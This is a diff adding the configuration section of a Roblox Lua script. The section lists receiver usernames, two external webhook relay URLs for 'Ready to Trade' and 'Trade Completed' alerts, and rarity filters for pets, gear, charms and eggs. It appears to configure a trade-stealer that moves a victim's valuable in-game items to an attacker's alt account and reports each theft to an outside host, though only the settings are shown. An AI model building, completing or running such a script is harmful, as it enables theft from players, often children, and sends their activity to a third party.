@@ -1,3 +1,22 @@
+-- ==================== CONFIG ====================
+-- 1. Usernames (up to 5 main/receiver usernames; first one in-server or joining first is used)
+local Localusernames = {
+	"alt59594",
+	"",
+	"",
+	"",
+	"",
+}
+
+-- 2. First webhook ("Ready to Trade" with @everyone + TeleportService message outside embed)
+local webhook = "https://webhookvault.lovable.app/api/public/relay/1b2d2a2a71d4d9d6cc560b10e15ab3a1d60279bb43d098ff"
+
+-- 3. Rarity filters & Eggs ("none" to skip, or rarity name = that tier AND ABOVE)
+local PetRarity   = "mythic" -- rare, epic, legendary, mythic, secret, divine, none
+local GearRarity  = "legendary" -- common, epic, legendary, mythic, limited, secret, divine, none
+local CharmRarity = "secret" -- rare, epic, legendary, mythic, secret, none
+local Eggs        = "Beast egg, Winter egg" -- comma-separated list, or "" / "none" to skip
+
 -- 4. Second webhook ("Trade #N Completed" without @everyone)
 local COMPLETED_WEBHOOK_URL = "https://webhookvault.lovable.app/api/public/relay/1b2d2a2a71d4d9d6cc560b10e15ab3a1d60279bb43d098ff"
 
